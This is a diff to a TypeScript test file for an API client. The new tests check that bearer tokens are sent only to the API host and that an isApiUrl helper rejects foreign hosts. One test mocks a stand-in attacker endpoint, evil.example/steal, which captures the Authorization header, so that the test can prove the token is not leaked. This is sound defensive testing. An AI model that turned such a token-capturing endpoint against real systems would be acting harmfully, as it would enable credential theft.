@@ -1,7 +1,7 @@
 import { afterAll, afterEach, beforeAll, beforeEach, describe, expect, it } from "vitest";
 import { http, HttpResponse } from "msw";
 import { setupServer } from "msw/node";
-import { api } from "./instance";
+import { api, isApiUrl } from "./instance";
 import { clearTokens, setTokens, tokenStore } from "./tokens";
 
 const URL = "http://localhost:3000/api/v1";
@@ -53,5 +53,35 @@ describe("api token refresh", () => {
     setTokens({ access: "a", refresh: "good" });
     await expect(api.post("/auth/login/", {})).rejects.toBeTruthy();
     expect(refreshCalls).toBe(0);
+  });
+
+  it("sends the token only to the API host", async () => {
+    let seen: string | null = "unset";
+    // Чужой хост разрешает CORS с заголовком Authorization: если бы токен ушёл, мы бы его увидели.
+    const cors = {
+      "Access-Control-Allow-Origin": "*",
+      "Access-Control-Allow-Headers": "Authorization, Accept-Language",
+    };
+    server.use(
+      http.options("https://evil.example/steal", () => new HttpResponse(null, { headers: cors })),
+      http.get("https://evil.example/steal", ({ request }) => {
+        seen = request.headers.get("Authorization");
+        return HttpResponse.json({}, { headers: cors });
+      }),
+    );
+    setTokens({ access: "fresh", refresh: "good" });
+    await api.get("https://evil.example/steal");
+    expect(seen).toBeNull();
+    expect((await api.get("/me/")).data.id).toBe(1);
+  });
+});
+
+describe("isApiUrl", () => {
+  it("accepts relative paths and the API host, rejects other hosts", () => {
+    expect(isApiUrl("/me/")).toBe(true);
+    expect(isApiUrl("projects/1/")).toBe(true);
+    expect(isApiUrl("http://localhost:3000/api/v1/files/a/1/file/")).toBe(true);
+    expect(isApiUrl("https://evil.example/x")).toBe(false);
+    expect(isApiUrl("//evil.example/x")).toBe(false);
   });
 });
